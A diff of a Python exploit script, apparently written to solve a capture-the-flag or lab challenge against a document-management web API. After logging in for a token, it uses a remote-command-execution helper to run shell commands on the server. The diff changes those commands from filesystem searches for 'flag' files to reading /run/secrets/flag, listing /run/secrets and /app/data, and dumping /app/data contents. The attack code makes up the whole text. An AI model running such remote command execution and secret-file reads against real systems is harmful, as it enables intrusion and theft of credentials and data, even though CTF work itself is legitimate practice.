@@ -29,8 +29,8 @@ try:
     token=json.loads(b)['token']
     s,b=req('GET','/api/documents',token=token)
     docid=json.loads(b)['documents'][0]['id']
-    log('FIND', rce("ls -la / /app 2>/dev/null; find / -maxdepth 4 -iname '*flag*' -not -path '/proc/*' -not -path '/sys/*' 2>/dev/null", token, docid))
-    log('CAT_GLOBS', rce("cat /flag* /app/flag* /srv/flag* /home/*/flag* /root/flag* /tmp/flag* 2>/dev/null", token, docid))
+    log('FIND', rce("cat /run/secrets/flag; echo; ls -la /run/secrets/ /app/data 2>/dev/null", token, docid))
+    log('CAT_GLOBS', rce("cat /app/data/* 2>/dev/null | head -c 3000", token, docid))
 except Exception:
     out.append('FATAL '+traceback.format_exc())
 open('ce-rce.txt','w').write('\n\n'.join(out))
